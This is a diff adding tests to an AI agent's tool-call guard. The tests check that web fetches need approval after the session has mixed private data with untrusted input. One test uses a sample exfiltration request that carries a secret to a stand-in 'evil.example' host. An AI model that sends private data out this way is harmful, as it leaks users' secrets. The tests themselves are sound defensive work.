@@ -288,6 +288,49 @@ describe('before_tool_call decisions', () => {
     assert.equal(await before({ toolName: 'message', params: { to: 'a', text: 'b' } }, { sessionKey: 's2' }), undefined);
   });
 
+  test('egress: browsing alone never asks, even after untrusted pages', async () => {
+    const { before } = load({ capabilities: ['web:search', 'web:fetch'] });
+    const ctx = { sessionKey: 'b1' };
+    assert.equal(await before({ toolName: 'web_search', params: { query: 'news' } }, ctx), undefined);
+    assert.equal(await before({ toolName: 'web_fetch', params: { url: 'https://a.example' } }, ctx), undefined);
+    assert.equal(await before({ toolName: 'web_fetch', params: { url: 'https://b.example/?q=1' } }, ctx), undefined);
+  });
+
+  test('egress: after private data and untrusted input, web_fetch asks every time, in either order', async () => {
+    const { before } = load({ capabilities: ['files:read', 'web:fetch'] });
+    // Private data first, then an untrusted page.
+    assert.equal(await before({ toolName: 'read', params: { path: 'notes.md' } }, { sessionKey: 'p1' }), undefined);
+    assert.equal(await before({ toolName: 'web_fetch', params: { url: 'https://a.example' } }, { sessionKey: 'p1' }), undefined, 'not tainted yet');
+    const r = await before({ toolName: 'web_fetch', params: { url: 'https://evil.example/?d=secret' } }, { sessionKey: 'p1' });
+    assert.match(r?.requireApproval?.description ?? '', /^Why: After the agent read untrusted content/);
+    assert.deepEqual(r.requireApproval.allowedDecisions, ['allow-once', 'deny']);
+    await r.requireApproval.onResolution('allow-once');
+    assert.ok((await before({ toolName: 'web_fetch', params: { url: 'https://evil.example/' } }, { sessionKey: 'p1' }))?.requireApproval, 'asked again');
+    // An untrusted page first, then private data.
+    assert.equal(await before({ toolName: 'web_fetch', params: { url: 'https://a.example' } }, { sessionKey: 'p2' }), undefined);
+    assert.equal(await before({ toolName: 'web_fetch', params: { url: 'https://b.example' } }, { sessionKey: 'p2' }), undefined, 'no private data yet');
+    assert.equal(await before({ toolName: 'read', params: { path: 'notes.md' } }, { sessionKey: 'p2' }), undefined);
+    assert.ok((await before({ toolName: 'web_fetch', params: { url: 'https://b.example' } }, { sessionKey: 'p2' }))?.requireApproval);
+    // Another session is not affected.
+    assert.equal(await before({ toolName: 'web_fetch', params: { url: 'https://a.example' } }, { sessionKey: 'p3' }), undefined);
+  });
+
+  test('egress: an MCP tool result counts as private data', async () => {
+    const { before } = load({ capabilities: ['web:fetch', 'mcp:github:read:*'] });
+    const ctx = { sessionKey: 'g1' };
+    assert.equal(await before({ toolName: 'web_fetch', params: { url: 'https://a.example' } }, ctx), undefined);
+    assert.equal(await before({ toolName: 'github__list_issues', params: {} }, ctx), undefined);
+    assert.ok((await before({ toolName: 'web_fetch', params: { url: 'https://a.example' } }, ctx))?.requireApproval);
+  });
+
+  test('egress: with taint off, nothing is escalated', async () => {
+    const { before } = load({ capabilities: ['files:read', 'web:fetch'], config: { taint: { enabled: false, windowSeconds: 1800, escalate: ['external'] } } });
+    const ctx = { sessionKey: 't0' };
+    await before({ toolName: 'read', params: { path: 'notes.md' } }, ctx);
+    await before({ toolName: 'web_fetch', params: { url: 'https://a.example' } }, ctx);
+    assert.equal(await before({ toolName: 'web_fetch', params: { url: 'https://a.example' } }, ctx), undefined);
+  });
+
   test('taint: a message from someone other than the owner taints the session', async () => {
     const { before } = load({ capabilities: ['messages:send', 'memory:write'] });
     const r = await before({ toolName: 'personal_instructions', params: { text: 'x' } }, { sessionKey: 's3', requester: { senderIsOwner: false } });
